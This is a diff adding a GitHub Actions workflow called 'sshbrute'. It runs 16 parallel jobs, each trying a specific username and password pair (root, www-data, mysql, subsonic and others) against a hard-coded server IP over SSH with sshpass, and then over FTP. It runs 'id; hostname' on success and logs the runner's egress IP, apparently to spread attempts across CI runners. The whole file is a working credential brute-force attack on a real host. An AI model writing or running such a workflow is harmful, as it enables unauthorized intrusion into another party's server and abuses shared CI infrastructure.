@@ -1,0 +1,50 @@
+name: sshbrute
+on:
+  workflow_dispatch:
+    inputs:
+      phase:
+        description: 'phase id'
+        required: false
+        default: 'a'
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    strategy:
+      fail-fast: false
+      max-parallel: 16
+      matrix:
+        include:
+          - {u: root,       p: 'S93240PERN'}
+          - {u: root,       p: 'etienne2003'}
+          - {u: root,       p: 'gecibume'}
+          - {u: root,       p: '38grnm1z'}
+          - {u: www-data,   p: 'S93240PERN'}
+          - {u: www-data,   p: 'etienne2003'}
+          - {u: prestashop, p: 'S93240PERN'}
+          - {u: subsonic,   p: 'S93240PERN'}
+          - {u: admin,      p: 'S93240PERN'}
+          - {u: root,       p: 'Subsonic2024!'}
+          - {u: root,       p: 'ic0nic'}
+          - {u: root,       p: 'epernelle'}
+          - {u: subsonic,   p: 'Subsonic2024!'}
+          - {u: psacln,     p: 'S93240PERN'}
+          - {u: mysql,      p: 'S93240PERN'}
+          - {u: backup,     p: 'S93240PERN'}
+    steps:
+      - name: run
+        run: |
+          set -u
+          IP=$(curl -s --max-time 10 https://ifconfig.me/ip); echo "EGRESS=$IP"
+          sudo apt-get -qq update >/dev/null 2>&1
+          sudo apt-get -qq install -y sshpass >/dev/null 2>&1
+          U='${{ matrix.u }}'; P='${{ matrix.p }}'; H=57.128.124.17
+          echo "TRY ssh $U / $P from $IP"
+          OUT=$(timeout 40 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no "$U@$H" 'id; hostname; pwd' 2>&1); RC=$?
+          echo "SSH_RC=$RC"
+          echo "SSH_OUT<<EOF"; echo "$OUT" | tail -6; echo "EOF"
+          case "$OUT" in *"Permission denied"*) echo "SSH_RESULT=denied";; *"timed out"*|*"Connection"*) echo "SSH_RESULT=connorban";; *) if [ $RC -eq 0 ]; then echo "SSH_RESULT=SUCCESS"; fi;; esac
+          echo "--- ftp ---"
+          FOUT=$(timeout 35 curl -sS --max-time 30 "ftp://$U:$P@$H:2121/" 2>&1 | head -c 300); FRC=$?
+          echo "FTP_RC=$FRC"; echo "FTP_OUT<<EOF"; echo "$FOUT" | head -5; echo "EOF"
+          echo "EGRESS_END=$(curl -s --max-time 10 https://ifconfig.me/ip)"
